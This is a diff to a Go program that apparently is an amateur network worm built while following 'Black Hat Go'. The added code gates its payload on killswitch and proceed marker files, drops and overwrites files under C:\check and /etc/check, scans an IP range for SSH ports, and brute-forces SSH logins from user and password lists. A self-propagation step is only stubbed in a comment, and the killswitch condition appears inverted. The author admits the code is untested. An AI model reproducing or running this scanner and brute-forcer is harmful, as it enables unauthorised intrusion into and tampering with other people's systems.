@@ -8,6 +8,7 @@ import (
 	"log"
 	"net"
 	"os"
+	"runtime"
 	"strconv"
 	"time"
 
@@ -62,6 +63,41 @@ var RDPPort = 455
 var urlFilename = "loot/ips.txt"
 var userFilename = "lists/users.txt"
 var pwFilename = "lists/passwords.txt"
+
+var winPathP = "C:\\check\\proceed.txt"
+var linPathP = "/etc/check/proceed.txt"
+var winPathK = "C:\\check\\killswitch.txt"
+var linPathK = "/etc/check/killswitch.txt"
+
+var winModFile = "C:\\check\\modifyme.txt"
+var linModFile = "/etc/check/modifyme.txt"
+
+var winDropFile = "C:\\check\\hellofromme.txt"
+var linDropFile = "/etc/check/hellofromme.txt"
+
+func checkIfFileExists(filename string) bool {
+	_, err := os.Stat(filename)
+	return !os.IsNotExist(err)
+}
+
+func checkIfNotFileExists(filename string) bool {
+	_, err := os.Stat(filename)
+	return os.IsNotExist(err)
+}
+
+// Two ways to detect Windows, both I nabbed from Stack Overflow
+// https://stackoverflow.com/questions/19847594/how-to-reliably-detect-os-platform-in-go
+func checkIfWindowsOS() bool {
+	if runtime.GOOS == "windows" {
+		return true
+	} else {
+		return false
+	}
+}
+
+func checkIfWindowsPath() bool {
+	return os.PathSeparator == '\\' && os.PathListSeparator == ';'
+}
 
 func dumpDetails(ip string, port int, doneChan chan bool, file *os.File) {
 	_, err := net.DialTimeout("tcp", ip+":"+strconv.Itoa(port), time.Second)
@@ -129,209 +165,196 @@ func testSSHAuth(url, username, password string, doneChan chan bool) {
 	doneChan <- true
 }
 
+func writeToFile(filename string, data string) {
+	// Writing to a file
+	file, err := os.OpenFile(filename, os.O_WRONLY|os.O_TRUNC|os.O_CREATE, 0666)
+	if err != nil {
+		log.Fatal(err)
+	}
+	defer file.Close()
+
+	// Write bytes to the file
+	byteSlice2 := []byte(data)
+	bytesWritten2, err := file.Write(byteSlice2)
+	if err != nil {
+		log.Fatal(err)
+	}
+	log.Println("Bytes written:", bytesWritten2)
+}
+
+func dropToFile(filename string, data string) {
+	file, err := os.Create(filename)
+
+	if err != nil {
+		log.Fatal(err)
+	}
+	log.Println(file)
+	defer file.Close()
+
+	// Write bytes to the file
+	byteSlice := []byte(data)
+	bytesWritten, err := file.Write(byteSlice)
+	if err != nil {
+		log.Fatal(err)
+	}
+	log.Println("Bytes written:", bytesWritten)
+}
+
 func main() {
 	//TIP <p>Press <shortcut actionId="ShowIntentionActions"/> when your caret is at the underlined text
 	// to see how GoLand suggests fixing the warning.</p><p>Alternatively, if available, click the lightbulb to view possible fixes.</p>
-
-	/*go test(100)
-	time.Sleep(2 * time.Second)
-
-	c := make(chan int)
-	go strlen("Hai", c)
-	go strlen("Goodbai", c)
-	x, y := <-c, <-c
-	fmt.Println(x, y, x*y)
-	time.Sleep(4 * time.Second)
-
-	s := "gopher"
-	fmt.Printf("Hello and welcome, %s!\n", s)
-
-	//FYI, later look into cross-compilation & a build cmdlet that works on Windows
-	// Look at ch. on files in Black Hat Go
-	fmt.Printf("Hello, Black Hat Gophers!\n")
-
-	f := Sonion{"Kris D", "Deltarune"}
-	b, _ := json.Marshal(f)
-	fmt.Println(string(b))
-	json.Unmarshal(b, &f)
-
-	if err := errorHandler(); err != nil {
-		fmt.Println(err)
-	}*/
 
 	//									   //
 	// This is where the real stuff begins //
 	//									   //
 
-	//TIP PT 1. Create + Drop file (test)
-
-	// Create file
-	newFile, err := os.Create("drop_here/test.txt")
-
-	if err != nil {
-		err := errorHandler(err)
-		if err != nil {
-			return
-		}
-		log.Fatal(err)
-	}
-	log.Println(newFile)
-	defer newFile.Close()
-
-	// Write bytes to the file
-	byteSlice := []byte("Add + Edit\nPooped out this file")
-	bytesWritten, err := newFile.Write(byteSlice)
-	if err != nil {
-		log.Fatal(err)
-	}
-	log.Println("Bytes written:", bytesWritten)
-
-	// Getting file info
-	fileInfo, err := os.Stat("check_here/killswitch.txt")
-	if err != nil {
-		err := errorHandler(err)
-		if err != nil {
-			return
-		}
-		log.Fatal(err)
-	}
-
-	fmt.Println("File name: ", fileInfo.Name())
-	fmt.Println("File size: ", fileInfo.Size())
-	fmt.Println("File Last Modified: ", fileInfo.ModTime())
-
-	// Checking if file exists
-	fileInfo2, err := os.Stat("check_here/onswitch.txt")
-	if err != nil {
-		if os.IsNotExist(err) {
-			log.Fatal(err)
-		}
-	}
-	log.Println("File exists, File Name:", fileInfo2.Name())
-	//log.Println(fileInfo)
-
-	// Writing to a file
-	file1, err := os.OpenFile("check_here/edit.txt", os.O_WRONLY|os.O_TRUNC|os.O_CREATE, 0666)
-	if err != nil {
-		log.Fatal(err)
-	}
-	defer file1.Close()
-
-	// Write bytes to the file
-	byteSlice2 := []byte("Wrote bytes to here\nWorm wuz here")
-	bytesWritten2, err := file1.Write(byteSlice2)
-	if err != nil {
-		log.Fatal(err)
-	}
-	log.Println("Bytes written:", bytesWritten2)
-
-	//TIP PT 2a. Scan ports
-
-	// Btw, the stuff down here I can't test because my laptop is being a chump
-	doneChannel := make(chan bool)
-
-	// Write open ports to file
-	/*portFile, err := os.Create("loot/ports.txt")
-	if err != nil {
-		err := errorHandler(err)
-		if err != nil {
-			return
-		}
-		log.Fatal(err)
-	}
-	log.Println(portFile)
-	defer portFile.Close()*/
-
-	dumpFile, err := os.Create(urlFilename)
-	if err != nil {
-		err := errorHandler(err)
-		if err != nil {
-			return
-		}
-		log.Fatal(err)
-	}
-	log.Println(dumpFile)
-	defer dumpFile.Close()
-
-	// Iterate over a range of IPs, return the port that's open
-	for octet := minOctet; octet <= maxOctet; octet++ {
-		var fullIP = ipAddr + strconv.Itoa(octet)
-
-		for port := minPort; port <= maxPort; port++ {
-			//go testTCPConnection(fullIP, port, doneChannel, portFile) // <- Might not even need this anymore?
-			if port == sshPort {
-				go dumpDetails(fullIP, port, doneChannel, dumpFile)
-			}
-		}
-	}
-
-	// Wait for routines to finish
-	for octet := minOctet; octet <= maxOctet; octet++ {
-		for port := minPort; port <= maxPort; port++ {
-			<-doneChannel
-		}
-	}
-
-	//TIP PT 2b. SSH/RDP into ports
-	// SSH
-	userFilename, pwFilename, urlFilename := checkArgs()
-
-	pwFile, err := os.Open(pwFilename)
-	if err != nil {
-		log.Fatal(err)
-	}
-	defer pwFile.Close()
-
-	userFile, err := os.Open(userFilename)
-	if err != nil {
-		log.Fatal(err)
-	}
-	defer userFile.Close()
-
-	// Technically we already have dump, but let's reopen it
-	urlFile, err := os.Open(urlFilename)
-	if err != nil {
-		log.Fatal(err)
-	}
-	defer urlFile.Close()
-
-	pwScanner := bufio.NewScanner(pwFile)
-	urlScanner := bufio.NewScanner(urlFile)
-	usrScanner := bufio.NewScanner(userFile)
-
-	doneChan := make(chan bool)
-	numThreads := 0
-	maxThreads := 3
-
-	// Nested for loop hell <3
-	// 0 clue if this will work
-	for urlScanner.Scan() {
-		numThreads++
-
-		url := urlScanner.Text()
-
-		for usrScanner.Scan() {
-			usr := usrScanner.Text()
-
-			for pwScanner.Scan() {
-				pw := pwScanner.Text()
-
-				go testSSHAuth(url, usr, pw, doneChan)
-
-				if numThreads > maxThreads {
-					<-doneChan
-					numThreads -= 1
-				}
-			}
-		}
-	}
-
 	// RDP or however you get into Windows
 	// Honestly I might just skip on out having it go to Windows idc
 
-	//TIP PT 3. Duplication + Send
-
 	//TIP PT 4a. Read files + Functionality/Determination
+	// Is this out of order? Yes, yes it is because I went and made everything nice and neat
+	// Below are my guardrails, so that nothing bad happens on a network I care about
+
+	// Check if killswitch exists
+	if checkIfNotFileExists(winPathK) || checkIfFileExists(linPathK) {
+		// Check if proceed file exists
+		log.Println("Does killswitch exist?")
+		if checkIfFileExists(winPathP) || checkIfFileExists(linPathP) {
+			log.Println("Does proceed exist?")
+			// Now we perform our functionality here
+
+			// Detect if windows, detect if Linux
+			// Honestly, not every system will have Go on it
+			// So checking via path separators too just in case
+			/*
+				var winModFile = "C:\\modifyme.txt"
+				var linModFile = "/etc/modifyme.txt"
+
+				var winDropFile = "C:\\hellofromme.txt"
+				var linDropFile = "/etc/hellofromme.txt"
+			*/
+			var greetings = "Greetings from,\nEdenic Knight of the Black Sun"
+			var wuzHere = "Wrote bytes to here\nKnight wuz here"
+
+			//TIP PT 1. Create + Drop file (test)
+			if checkIfWindowsOS() || checkIfWindowsPath() {
+				log.Println("Are we Windows?")
+				// We go Windows
+
+				// Drop files
+				dropToFile(winDropFile, greetings)
+
+				// Create file
+				writeToFile(winModFile, wuzHere)
+			} else {
+				// We go Linux
+				log.Println("Are we Linux?")
+
+				// Drop files
+				dropToFile(linDropFile, greetings)
+
+				// Create file
+				writeToFile(linModFile, wuzHere)
+			}
+
+			//TIP PT 2a. Port scan
+			// Scan ports and dump to file
+			log.Println("Scan Ports")
+			doneChannel := make(chan bool)
+
+			// Write ports to file
+			dumpFile, err := os.Create(urlFilename)
+			if err != nil {
+				err := errorHandler(err)
+				if err != nil {
+					return
+				}
+				log.Fatal(err)
+			}
+			log.Println(dumpFile)
+			defer dumpFile.Close()
+
+			// Iterate over a range of IPs, return the port that's open
+			for octet := minOctet; octet <= maxOctet; octet++ {
+				var fullIP = ipAddr + strconv.Itoa(octet)
+
+				for port := minPort; port <= maxPort; port++ {
+					if port == sshPort {
+						go dumpDetails(fullIP, port, doneChannel, dumpFile)
+					}
+				}
+			}
+
+			// Wait for routines to finish
+			for octet := minOctet; octet <= maxOctet; octet++ {
+				for port := minPort; port <= maxPort; port++ {
+					<-doneChannel
+				}
+			}
+
+			//TIP PT 2b. SSH/RDP into ports
+			// SSH
+			userFilename, pwFilename, urlFilename := checkArgs()
+
+			pwFile, err := os.Open(pwFilename)
+			if err != nil {
+				log.Fatal(err)
+			}
+			defer pwFile.Close()
+
+			userFile, err := os.Open(userFilename)
+			if err != nil {
+				log.Fatal(err)
+			}
+			defer userFile.Close()
+
+			// Technically we already have dump, but let's reopen it
+			urlFile, err := os.Open(urlFilename)
+			if err != nil {
+				log.Fatal(err)
+			}
+			defer urlFile.Close()
+
+			pwScanner := bufio.NewScanner(pwFile)
+			urlScanner := bufio.NewScanner(urlFile)
+			usrScanner := bufio.NewScanner(userFile)
+
+			doneChan := make(chan bool)
+			numThreads := 0
+			maxThreads := 3
+
+			// Nested for loop hell <3
+			// 0 clue if this will work
+			// Check /var/log/auth.log to see if the login worked
+			for urlScanner.Scan() {
+				numThreads++
+
+				url := urlScanner.Text()
+
+				for usrScanner.Scan() {
+					usr := usrScanner.Text()
+
+					for pwScanner.Scan() {
+						pw := pwScanner.Text()
+
+						go testSSHAuth(url, usr, pw, doneChan)
+
+						if numThreads > maxThreads {
+							<-doneChan
+							numThreads -= 1
+						}
+					}
+				}
+			}
+
+			//TIP PT 3. Duplication + Send
+			// Send self over
+		} else {
+			log.Println("Proceed does not exist")
+		}
+	} else {
+		log.Println("Killswitch does exist")
+	}
 
 	//TIP PT 4b. Modify + Drop files
 }
